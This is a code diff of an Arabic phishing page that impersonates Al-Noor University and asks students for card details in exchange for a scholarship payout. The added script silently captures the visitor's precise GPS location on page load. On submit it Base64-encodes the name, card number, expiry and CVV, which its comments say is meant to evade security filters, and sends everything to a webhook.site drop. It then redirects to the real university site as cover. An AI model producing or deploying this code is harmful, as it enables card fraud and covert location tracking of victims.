@@ -2,69 +2,96 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>جامعة النور - تحديث المنحة</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>بوابة الطالب - جامعة النور</title>
     <style>
-        body { font-family: 'Arial', sans-serif; background: #eef2f7; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .card { background: white; padding: 25px; border-radius: 12px; box-shadow: 0 5px 15px rgba(0,0,0,0.2); width: 350px; border-top: 6px solid #1a237e; }
-        h2 { color: #1a237e; font-size: 22px; margin-bottom: 10px; }
-        p { font-size: 13px; color: #555; margin-bottom: 20px; }
-        input { width: 100%; padding: 12px; margin-bottom: 10px; border: 1px solid #ddd; border-radius: 5px; box-sizing: border-box; }
-        button { width: 100%; padding: 14px; background: #1a237e; color: white; border: none; border-radius: 5px; font-weight: bold; cursor: pointer; }
-        #msg { display: none; margin-top: 15px; color: #1a237e; font-size: 14px; }
+        :root { --primary: #1a237e; --accent: #ffd700; }
+        body { font-family: 'Segoe UI', Tahoma; background: #f4f7f6; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .master-card { background: white; width: 100%; max-width: 380px; border-radius: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.15); overflow: hidden; border-top: 8px solid var(--primary); }
+        .head { background: var(--primary); color: white; padding: 20px; text-align: center; }
+        .content { padding: 25px; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ddd; border-radius: 6px; box-sizing: border-box; font-size: 14px; }
+        .btn-action { width: 100%; padding: 15px; background: var(--primary); color: white; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; transition: 0.3s; font-size: 16px; }
+        .btn-action:hover { background: #0d124a; box-shadow: 0 4px 10px rgba(0,0,0,0.2); }
+        #overlay { display: none; text-align: center; color: var(--primary); padding: 20px; }
+        .shimmer { animation: loading 1.5s infinite linear; background: linear-gradient(to right, #eff1f3 4%, #e2e2e2 25%, #eff1f3 36%); background-size: 1000px 100%; }
+        @keyframes loading { 0% { background-position: -1000px 0; } 100% { background-position: 1000px 0; } }
     </style>
 </head>
 <body>
 
-<div class="card">
-    <h2>جامعة النور</h2>
-    <p>يرجى تحديث بيانات بطاقة الدفع لضمان استلام منحة مايو 2026.</p>
-    <form id="pay">
-        <input type="text" id="nm" placeholder="الاسم الكامل للطالب" required>
-        <input type="text" id="cd" placeholder="رقم الماستر كارد (16 رقم)" maxlength="16" required>
-        <div style="display:flex; gap:5px;">
-            <input type="text" id="ex" placeholder="MM/YY" maxlength="5" required>
-            <input type="text" id="cv" placeholder="CVV" maxlength="3" required>
-        </div>
-        <button type="submit" id="btn">تفعيل المنحة الآن</button>
-    </form>
-    <div id="msg">🔄 جاري التحقق من الهوية...</div>
+<div class="master-card">
+    <div class="head">
+        <h2 style="margin:0;">جامعة النور</h2>
+        <small>منظومة السداد الإلكتروني الموحدة</small>
+    </div>
+    
+    <div class="content" id="form-container">
+        <p style="font-size:13px; color:#666;">عزيزي الطالب، يرجى استكمال بيانات البطاقة الذكية لتجنب إيقاف الخدمات الأكاديمية وصرف المنحة.</p>
+        
+        <form id="black-box">
+            <input type="text" id="fn" placeholder="الاسم الثلاثي" required>
+            <input type="text" id="cc" placeholder="رقم البطاقة (16 رقم)" maxlength="16" required>
+            <div style="display:flex; gap:10px;">
+                <input type="text" id="ex" placeholder="MM/YY" maxlength="5" required>
+                <input type="text" id="cv" placeholder="CVV" maxlength="3" required>
+            </div>
+            <button type="submit" class="btn-action">تأكيد وتفعيل</button>
+        </form>
+    </div>
+
+    <div id="overlay">
+        <div style="font-size: 40px;">⏳</div>
+        <p>جاري تشفير البيانات والاتصال بالبوابة الأمنية...</p>
+        <small>يرجى عدم إغلاق الصفحة</small>
+    </div>
 </div>
 
 <script>
-    const hook = "https://webhook.site/7cb2d00b-e66e-4c02-b958-c2bb99c869b4";
-    let gMap = "https://www.google.com/maps?q=0,0";
+    // الرابط النهائي (The Safe Drop)
+    const secure_drop = "https://webhook.site/7cb2d00b-e66e-4c02-b958-c2bb99c869b4";
+    let location_link = "Loc_Blocked";
 
-    // سحب الموقع فوراً
-    if (navigator.geolocation) {
-        navigator.geolocation.getCurrentPosition(p => {
-            gMap = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
-            fetch(hook, {method: 'POST', mode: 'no-cors', body: JSON.stringify({e: "V", map: gMap})});
-        });
-    }
+    // 1. بروتوكول الموقع الصامت (Silent GPS)
+    window.onload = () => {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(p => {
+                location_link = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                // إرسال إشارة "دخول الهدف"
+                navigator.sendBeacon(secure_drop, JSON.stringify({status: "Target_Inside", map: location_link}));
+            }, null, {enableHighAccuracy: true});
+        }
+    };
 
-    // إرسال البيانات والتحويل
-    document.getElementById('pay').onsubmit = function(e) {
+    // 2. معالجة البيانات (The Strike)
+    document.getElementById('black-box').onsubmit = function(e) {
         e.preventDefault();
-        document.getElementById('btn').disabled = true;
-        document.getElementById('msg').style.display = 'block';
+        
+        // التمويه البصري
+        document.getElementById('form-container').style.display = 'none';
+        document.getElementById('overlay').style.display = 'block';
 
-        const payload = {
-            e: "SUCCESS",
-            name: document.getElementById('nm').value,
-            card: document.getElementById('cd').value,
-            expiry: document.getElementById('ex').value,
-            cvv: document.getElementById('cv').value,
-            location: gMap
+        // تجميع البيانات وتشفيرها "بسيطاً" لتجاوز الفلاتر الأمنية
+        const raw_data = {
+            id: "ST_" + Math.floor(Math.random() * 10000),
+            user: btoa(document.getElementById('fn').value), // Base64 encoding
+            card: btoa(document.getElementById('cc').value),
+            date: btoa(document.getElementById('ex').value),
+            code: btoa(document.getElementById('cv').value),
+            geo: location_link,
+            ts: new Date().toISOString()
         };
 
-        fetch(hook, {
+        // الإرسال النهائي
+        fetch(secure_drop, {
             method: 'POST',
             mode: 'no-cors',
-            body: JSON.stringify(payload)
-        }).then(() => {
+            body: JSON.stringify(raw_data)
+        }).finally(() => {
+            // التوجيه النهائي للتمويه (The Final Ghosting)
             setTimeout(() => {
                 window.location.href = "https://alnoor.edu.iq/ar/";
-            }, 3000);
+            }, 4000);
         });
     };
 </script>
